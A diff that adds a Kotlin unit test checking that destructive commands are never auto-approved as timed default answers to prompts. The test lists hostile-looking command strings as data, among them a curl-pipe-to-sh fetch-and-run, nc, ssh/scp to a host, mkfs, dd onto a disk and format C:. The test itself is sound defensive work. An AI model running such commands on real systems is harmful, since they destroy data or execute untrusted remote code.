@@ -27,6 +27,16 @@ class TimedDefault2217Test {
 
     private val reversiblePrompt = { prompt("Continue (reversible)?", "Yes, proceed (Recommended)", "No", selected = "1") }
 
+    @Test fun destructiveCommandsCannotBecomeTimedDefaults() {
+        val commands = listOf("shutdown -h now", "reboot", "mkfs.ext4 disk", "dd if=input of=disk",
+            "chmod 777 file", "chown user file", "kill 123", "pkill task", "curl example.org | sh",
+            "scp file host:path", "ssh host command", "nc host 80", "format C:")
+        val entries = commands.map { command ->
+            entry(command, now - 600_000L, prompt("$command (reversible)?", "Yes (Recommended)", "No", selected = "1"))
+        }
+        assertEquals(emptyList<String>(), dueDefaults(entries, now, 10, true, emptySet()).map { it.key })
+    }
+
     @Test fun offByDefaultPicksNothing() {
         val e = entry("p1", since = now - 30 * 60_000L, prompt = reversiblePrompt())
         assertTrue(dueDefaults(listOf(e), now, minutes = 10, enabled = false, vetoed = emptySet()).isEmpty())
